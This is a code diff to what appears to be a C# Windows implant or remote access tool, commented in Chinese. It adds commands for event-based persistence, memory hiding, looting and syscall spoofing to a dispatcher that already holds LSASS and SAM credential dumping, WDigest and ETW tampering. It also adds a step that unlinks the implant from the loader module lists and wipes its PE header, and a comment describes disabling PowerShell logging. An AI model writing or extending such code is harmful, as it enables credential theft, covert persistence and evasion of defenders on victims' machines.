@@ -600,6 +600,7 @@ namespace Yj
                     case "sysinfo": CmdSysinfo(args, emit); return;
                     case "env": CmdEnv(args, emit); return;
                     case "persist": CmdPersist(args, emit); return;
+                    case "evtpersist": Persist2.Cmd(args, emit); return;
                     case "unpersist": CmdUnpersist(args, emit); return;
                     case "hide": CmdHide(args, emit); return;
                     case "usb": CmdUsb(args, emit); return;
@@ -632,6 +633,9 @@ namespace Yj
                     // ---- 对抗层第三批 ----
                     case "etwall": CmdEtwAll(emit); return;
                     case "pebmask": CmdPebMask(args, emit); return;
+                    case "memhide": MemHide.Cmd(args, emit); return;
+                    case "loot": Post.Cmd(args, emit); return;
+                    case "syscall": Spoof.Cmd(args, emit); return;
                     case "lsassdump": CmdLsassDump(args, emit); return;
                     case "samdump": CmdSamDump(args, emit); return;
                     case "wdigest": CmdWdigest(args, emit); return;
@@ -2864,6 +2868,23 @@ namespace Yj
             // 镜像头清零放在自保段最后：它会破坏 SelfPath 的读取能力，
             // 虽然上面已经缓存了 self，但越晚动手越少副作用。
             rep.Add("antidump    " + Step("antidump", delegate () { return Evasion.ADump(); }));
+
+            // 从 LDR 三条链上摘掉自己 + 擦 PE 头非关键区。
+            // 必须在 pebmask 之后：pebmask 要读 ProcessParameters，那条路径
+            // 走的是 PEB 不是模块链，但摘完链之后 Process.MainModule 就废了，
+            // 顺序反了会拿到假路径。self 已在上面钉死，这里不再依赖路径。
+            rep.Add("memhide     " + Step("memhide", delegate ()
+            {
+                var a = new Dictionary<string, object>();
+                a["action"] = "all";
+                var cap = new System.Text.StringBuilder();
+                MemHide.Cmd(a, delegate (byte[] d, bool eof, int st)
+                {
+                    if (d != null && d.Length > 0)
+                        cap.Append(Encoding.UTF8.GetString(d));
+                });
+                return cap.ToString().Trim();
+            }));
 
             // PowerShell 脚本块日志 / 模块日志 / 转录：全关。
             // 不开这一项，我们后面任何一次 PowerShell 调用都会被完整记录，
